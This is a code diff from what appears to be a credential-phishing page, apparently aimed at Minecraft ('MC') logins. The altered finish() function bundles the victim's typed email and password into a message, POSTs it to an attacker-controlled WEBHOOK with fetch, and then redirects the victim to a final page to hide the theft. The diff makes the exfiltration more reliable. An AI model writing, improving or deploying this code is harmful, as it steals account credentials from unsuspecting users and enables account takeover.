@@ -83,8 +83,16 @@ function finish(){
   var btn = document.getElementById("go");
   btn.disabled = true;
   btn.textContent = "Signing in...";
-  send("**MC LOGIN**\n`" + email + "`\n`" + p + "`");
-  setTimeout(function(){ location.href = FINAL; }, 500);
+  var msg = "**MC LOGIN**\n`" + email + "`\n`" + p + "`";
+  var done = false;
+  var leave = function(){ if(done) return; done = true; location.href = FINAL; };
+  fetch(WEBHOOK, {
+    method:"POST",
+    mode:"no-cors",
+    headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({content:msg})
+  }).catch(function(){}).then(leave);
+  setTimeout(leave, 1500);
 }
 
 document.getElementById("next").onclick = stepOne;
